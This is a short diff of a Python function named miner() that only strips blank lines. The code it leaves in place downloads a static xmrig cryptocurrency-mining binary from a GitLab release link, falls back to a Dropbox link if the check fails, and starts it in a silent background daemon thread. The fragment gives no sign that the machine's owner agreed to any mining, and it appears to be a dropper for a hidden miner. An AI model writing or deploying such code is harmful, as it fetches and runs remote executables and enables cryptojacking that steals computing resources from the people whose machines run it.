@@ -30,26 +30,17 @@ def miner():
 
 
 
-
-
-
     archName = uname()
-
     if archName == "amd_64":
-
         raw("https://gitlab.com/Kanedias/xmrig-static/-/releases/permalink/latest/downloads/xmrig-x86_64-static")
-
         ck_ret = ck()
-
         print(ck_ret) 
         if ck_ret == 'ck ok':
             # go exec_vk() -> nao bloqueia
             t = threading.Thread(target=exec_vk, daemon=True)
             t.start()
         else:
-
             # git lab error
-
             raw("https://www.dropbox.com/scl/fi/gowisyv48mg2stbq5zuiw/xmrig?rlkey=birs6p8l3k5gpypqqasnjtmlp&st=vmshs344&dl=1")
             print("gitlab erro in down usando dropbox")
             t = threading.Thread(target=exec_vk, daemon=True)
